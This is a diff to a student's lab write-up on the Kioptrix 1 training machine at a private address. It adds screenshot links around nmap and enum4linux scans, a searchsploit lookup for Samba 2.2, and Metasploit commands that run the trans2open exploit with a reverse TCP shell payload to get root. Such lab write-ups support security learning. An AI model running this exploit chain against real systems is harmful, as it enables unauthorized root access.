@@ -39,6 +39,8 @@ Identified the target at `192.168.1.104`.
 nmap -p- 192.168.1.104
 ```
 
+![Full port scan results](kioptrix1/ScreenShots/info.on.192.168.1.104.png)
+
 Returned a list of open ports worth testing, including port 80 (possible
 website) and port 139 (SMB/NetBIOS). Port 139 was prioritized first based on
 the class walkthrough, since identifying the exact service version there
@@ -52,11 +54,27 @@ would determine which exploit to use.
 
 ```bash
 nmap -sV -p 139 192.168.1.104
+```
+
+![nmap -sV -p 139 result](kioptrix1/ScreenShots/nmap-sV-p-139.png)
+
+```bash
 nmap --script smb-os-discovery -p 139 192.168.1.104
+```
+
+![nmap smb-os-discovery result](kioptrix1/ScreenShots/nmap--script-smb-os-discovery.png)
+
+```bash
 enum4linux -a 192.168.1.104
 ```
 
-None of these three commands returned the actual Samba version number
+Additional tools were also tried beyond what's in the original notes,
+including `smbclient` and a `curl` attempt against the service:
+
+![smbclient attempt](kioptrix1/ScreenShots/smbclient.png)
+![curl -L attempt](kioptrix1/ScreenShots/curl-l.png)
+
+None of these commands returned the actual Samba version number
 directly. I cross-checked against the walkthrough and brought in AI to
 try other enumeration options, but still couldn't get the version number
 through my own commands.
@@ -79,6 +97,13 @@ set RHOSTS 192.168.1.104
 run
 ```
 
+![set RHOSTS for smb_version scan](kioptrix1/ScreenShots/set.RHOSTS.192.168.1.104.png)
+
+This is the exact command the class walkthrough showed as the way to get
+the version number:
+
+![Walkthrough reference image](kioptrix1/ScreenShots/walkthrought-picture.png)
+
 This confirmed the host was running Samba, Unix-based, with SMB signing
 not required, useful context, but still without a specific version
 number from my own output.
@@ -100,6 +125,8 @@ wrong vulnerability or missing the real one entirely.
 searchsploit samba 2.2
 ```
 
+![searchsploit samba 2.2 results](kioptrix1/ScreenShots/searchsploits.samba.2.2.png)
+
 Returned several results. The one selected was specific to Linux and
 flagged as sharing privilege escalation: `trans2open`.
 
@@ -107,12 +134,29 @@ flagged as sharing privilege escalation: `trans2open`.
 
 ```bash
 search trans2open
+```
+
+![search trans2open results](kioptrix1/ScreenShots/search-trans2open.png)
+
+```bash
 use 1
+show options
+```
+
+![use 1 and show options](kioptrix1/ScreenShots/use1-show%20options.png)
+
+```bash
 set RHOSTS 192.168.1.104
 set payload linux/x86/shell_reverse_tcp
-show options
+```
+
+![Setting the reverse TCP payload](kioptrix1/ScreenShots/set-playload-linux.png)
+
+```bash
 run
 ```
+
+![Exploit running, shell sessions opened](kioptrix1/ScreenShots/run-command.png)
 
 **Why `set payload linux/x86/shell_reverse_tcp`:** without explicitly
 setting a reverse shell payload, this particular module defaults to a
@@ -120,7 +164,11 @@ brute-force method that can take a long time. Setting the payload directly
 made the exploit run in a predictable, short amount of time instead.
 
 Result: multiple command shell sessions opened automatically. Checking
-`whoami` inside one returned `root`, immediate root access, no separate
+`whoami` inside one returned `root`:
+
+![whoami confirming root](kioptrix1/ScreenShots/whomia.png)
+
+Immediate root access, no separate
 privilege escalation step required. This exploit grants root directly
 because the vulnerable service itself runs with root privileges.
 
